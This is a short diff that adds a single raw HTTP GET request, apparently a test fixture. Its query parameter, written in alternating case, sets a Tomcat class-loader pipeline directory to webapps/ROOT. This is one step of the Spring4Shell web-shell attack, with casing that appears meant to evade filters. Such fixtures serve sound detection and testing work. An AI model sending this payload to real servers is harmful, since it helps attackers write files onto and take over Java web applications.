@@ -1,0 +1,4 @@
+GET /a?file=cLaSs.MoDuLe.ClAsSlOaDeR.rEsOuRcEs.CoNtExT.pArEnT.pIpElInE.fIrSt.DiReCtOrY%3DwEbApPs/RoOt HTTP/1.1
+Host: demo.example.com
+Connection: close
+
